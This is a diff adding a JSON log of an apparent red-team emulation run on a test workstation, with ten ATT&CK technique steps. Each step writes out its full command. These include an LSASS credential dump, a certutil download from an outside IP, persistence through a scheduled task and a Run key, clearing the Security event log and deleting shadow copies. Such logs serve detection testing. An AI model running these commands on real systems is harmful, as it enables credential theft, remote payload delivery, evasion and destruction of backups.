@@ -1,0 +1,90 @@
+{
+  "run_id": "RUN-2026-11",
+  "framework": "atomic-style emulation plan",
+  "operator": "CORP\\redteam_op",
+  "host": "WS-TEST-01",
+  "start": "2026-11-20T17:00:00Z",
+  "procedures": [
+    {
+      "step": 1,
+      "technique": "T1059.001",
+      "name": "Encoded PowerShell",
+      "command": "powershell.exe -nop -enc VwByAGkAdABlAC0ASABvAHMAdAA=",
+      "executed_at": "2026-11-20T17:00:00Z",
+      "status": "success"
+    },
+    {
+      "step": 2,
+      "technique": "T1003.001",
+      "name": "LSASS dump via comsvcs",
+      "command": "rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump 640 C:\\Temp\\ls.dmp full",
+      "executed_at": "2026-11-20T17:03:00Z",
+      "status": "success"
+    },
+    {
+      "step": 3,
+      "technique": "T1105",
+      "name": "Certutil download",
+      "command": "certutil -urlcache -f http://198.51.100.10/a.txt C:\\Temp\\a.txt",
+      "executed_at": "2026-11-20T17:06:00Z",
+      "status": "success"
+    },
+    {
+      "step": 4,
+      "technique": "T1053.005",
+      "name": "Scheduled task persistence",
+      "command": "schtasks /create /sc daily /tn \"AtomicTask\" /tr \"C:\\Temp\\a.exe\" /st 09:00",
+      "executed_at": "2026-11-20T17:09:00Z",
+      "status": "success"
+    },
+    {
+      "step": 5,
+      "technique": "T1047",
+      "name": "WMIC process create",
+      "command": "wmic process call create \"notepad.exe\"",
+      "executed_at": "2026-11-20T17:12:00Z",
+      "status": "success"
+    },
+    {
+      "step": 6,
+      "technique": "T1547.001",
+      "name": "Run key persistence",
+      "command": "reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v Atomic /t REG_SZ /d \"C:\\Temp\\a.exe\" /f",
+      "executed_at": "2026-11-20T17:15:00Z",
+      "status": "success"
+    },
+    {
+      "step": 7,
+      "technique": "T1070.001",
+      "name": "Clear Security event log",
+      "command": "wevtutil cl Security",
+      "executed_at": "2026-11-20T17:18:00Z",
+      "status": "success"
+    },
+    {
+      "step": 8,
+      "technique": "T1087.002",
+      "name": "Domain account discovery",
+      "command": "net user /domain",
+      "executed_at": "2026-11-20T17:21:00Z",
+      "status": "success"
+    },
+    {
+      "step": 9,
+      "technique": "T1490",
+      "name": "Delete shadow copies",
+      "command": "vssadmin delete shadows /all /quiet",
+      "executed_at": "2026-11-20T17:24:00Z",
+      "status": "success"
+    },
+    {
+      "step": 10,
+      "technique": "T1218.011",
+      "name": "Rundll32 JavaScript execution",
+      "command": "rundll32.exe javascript:\"\\..\\mshtml,RunHTMLApplication \";alert(1)",
+      "executed_at": "2026-11-20T17:27:00Z",
+      "status": "failed"
+    }
+  ],
+  "end": "2026-11-20T17:30:00Z"
+}
